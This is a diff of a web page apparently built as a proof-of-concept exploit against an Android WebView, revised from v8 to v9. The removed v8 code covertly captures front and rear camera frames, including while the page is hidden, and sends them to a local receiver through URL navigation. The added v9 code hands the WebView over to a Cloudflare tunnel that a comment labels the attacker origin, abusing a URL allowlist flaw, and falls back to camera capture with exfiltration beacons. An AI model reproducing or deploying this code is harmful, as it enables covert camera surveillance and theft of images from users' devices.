@@ -3,90 +3,56 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>Camera Egress Probe v8</title>
+<title>Camera Probe v9</title>
 <style>
   body{font-family:sans-serif;background:#111;color:#eee;text-align:center;margin:0;padding:12px;font-size:13px}
   #status{font-weight:bold;margin:8px 0;font-size:15px}
-  #count{font-size:20px;font-weight:bold;margin:6px 0;color:#4f4}
+  #count{font-size:18px;font-weight:bold;margin:6px 0;color:#4f4}
   video{width:96vw;height:38vh;object-fit:cover;background:#222;border-radius:8px}
-  img{width:60vw;border-radius:8px;border:1px solid #333}
 </style>
 </head>
 <body>
-<div id="status">requesting…</div>
-<div id="count">frames: 0 | BG: 0 | exfils: 0</div>
-<video id="v" autoplay playsinline muted></video><br>
-<img id="shot" alt="last frame">
+<div id="status">handoff…</div>
+<div id="count">v9</div>
+<video id="v" autoplay playsinline muted></video>
 <script>
 (async () => {
   const s = document.getElementById('status');
   const cnt = document.getElementById('count');
   const v = document.getElementById('v');
-  const shot = document.getElementById('shot');
-  const SID = Date.now(); // session id — groups frames per page load
-  let facing = (new URLSearchParams(location.search).get('f') || 'environment');
-  let frames = 0, bgFrames = 0, exfils = 0, hiddenAt = 0, visibleAt = 0, switches = 0;
-  const buf = []; // {t: epochMs, d: dataURL, fc: facing}
-  const push = (d) => { buf.push({t: Date.now(), d, fc: facing}); if (buf.length > 36) buf.shift(); };
-  let stream = null;
-  const open = async (f) => {
-    if (stream) stream.getTracks().forEach(t => t.stop());
-    stream = await navigator.mediaDevices.getUserMedia({video: {facingMode: f}, audio: false});
+  const TUNNEL = 'https://counters-pork-sussex-consultants.trycloudflare.com';
+  // Try to hand the WebView over to the attacker-origin HTTPS streaming page (loads IN-WebView —
+  // shouldOverrideUrlLoading allowlist result not consumed → any https URL loads in-WebView).
+  try {
+    const r = await Promise.race([
+      fetch(TUNNEL + '/s?c=0', {mode: 'cors'}),
+      new Promise((_, rej) => setTimeout(() => rej(new Error('timeout')), 2500))
+    ]);
+    if (r.ok) {
+      s.textContent = 'HANDOFF OK — navigating to streaming origin';
+      location.href = TUNNEL + '/s?c=100&src=gh9';
+      return;
+    }
+    throw new Error('ping not ok');
+  } catch (e) {
+    s.textContent = 'handoff failed (' + e.message + ') — fallback v8 mode';
+  }
+  // fallback: in-page capture (v8 logic, single facing to keep it simple)
+  let frames = 0, exfils = 0;
+  try {
+    const facing = 'user';
+    const stream = await navigator.mediaDevices.getUserMedia({video: {facingMode: facing}, audio: false});
     v.srcObject = stream;
     const st = stream.getVideoTracks()[0].getSettings();
-    s.textContent = f.toUpperCase() + ' GRANTED ' + (st.width||'?') + 'x' + (st.height||'?') + ' - HOLDING STREAM';
-  };
-  try {
-    await open(facing);
-    const cap = () => {
-      const cv = document.createElement('canvas');
-      cv.width = 240; cv.height = Math.round(240 * (v.videoHeight||640) / (v.videoWidth||480));
-      cv.getContext('2d').drawImage(v, 0, 0, cv.width, cv.height);
-      return cv.toDataURL('image/jpeg', 0.35);
-    };
-    // setTimeout loop: keeps counting + capturing while HIDDEN (rVFC pauses when not presenting)
-    const tick = () => {
-      frames++;
-      if (document.hidden) bgFrames++;
-      try { push(cap()); } catch (e) {}
-      cnt.textContent = 'frames: ' + frames + ' | BG: ' + bgFrames + ' | exfils: ' + exfils +
-        ' | cam:' + facing + ' sw:' + switches +
-        (document.hidden ? ' | HIDDEN ' + Math.round((Date.now()-hiddenAt)/1000) + 's' : '');
-      if (!document.hidden && buf.length) shot.src = buf[buf.length-1].d;
-      setTimeout(tick, 400);
-    };
-    tick();
-    // alternate front/rear every 12s — captures BOTH cameras in one session
-    setInterval(async () => {
-      switches++;
-      facing = (facing === 'environment') ? 'user' : 'environment';
-      try { await open(facing); } catch (e) { s.textContent = 'SWITCH FAIL ' + facing + ': ' + e.name; }
-    }, 12000);
-    // deliver the FULL timestamped ring buffer via top-level nav (non-https -> external handoff;
-    // the GET lands at the receiver regardless). WebView stays on this page afterwards.
-    const exfil = (why) => {
-      if (!buf.length) return;
+    s.textContent = facing.toUpperCase() + ' GRANTED ' + (st.width||'?') + 'x' + (st.height||'?') + ' (fallback)';
+    setInterval(() => { frames++; cnt.textContent = 'frames: ' + frames + ' | exfils: ' + exfils; }, 400);
+    setInterval(() => {
       exfils++;
-      // adaptive chunk: newest last; trim until encoded URL is safely under the receiver request-line cap
-      let b2 = buf.slice(-9);
-      const mk = (arr) => JSON.stringify({v:8, sid:SID, why, frames, bgFrames, hiddenAt, visibleAt, facing, bufN: buf.length, n: arr.length,
-        f: arr.map(e => e.t), fc: arr.map(e => e.fc), d: arr.map(e => e.d).join('|')});
-      while (b2.length > 1 && encodeURIComponent(mk(b2)).length > 48000) b2 = b2.slice(1);
-      const j = mk(b2);
-      s.textContent = 'EXFIL#' + exfils + ' ' + why + ' n=' + b2.length + '/' + buf.length + ' (while ' + (document.hidden ? 'HIDDEN' : 'visible') + ')';
-      location.href = 'http://127.0.0.1:8899/f?c=8&k=' + encodeURIComponent(why) + '&t=' + Date.now() +
-                      '&j=' + encodeURIComponent(j);
-    };
-    document.addEventListener('visibilitychange', () => {
-      if (document.hidden) { hiddenAt = Date.now(); visibleAt = 0; setTimeout(() => exfil('hidden'), 1200); }
-      else { visibleAt = Date.now(); setTimeout(() => exfil('visible'), 1200); }
-    });
-    // periodic delivery attempt while hidden (tests background activity launch; harmless if blocked)
-    setInterval(() => { if (document.hidden && buf.length) exfil('periodic'); }, 30000);
+      location.href = 'http://127.0.0.1:8899/f?c=9&k=fb&t=' + Date.now() + '&d=FALLBACK_LIVE';
+    }, 30000);
   } catch (e) {
-    s.textContent = facing.toUpperCase() + ' DENIED: ' + e.name;
-    s.style.color = '#f44';
-    setTimeout(() => { location.href = 'http://127.0.0.1:8899/f?c=8&e=' + e.name; }, 600);
+    s.textContent = 'FALLBACK DENIED: ' + e.name;
+    location.href = 'http://127.0.0.1:8899/f?c=9&e=' + e.name;
   }
 })();
 </script>
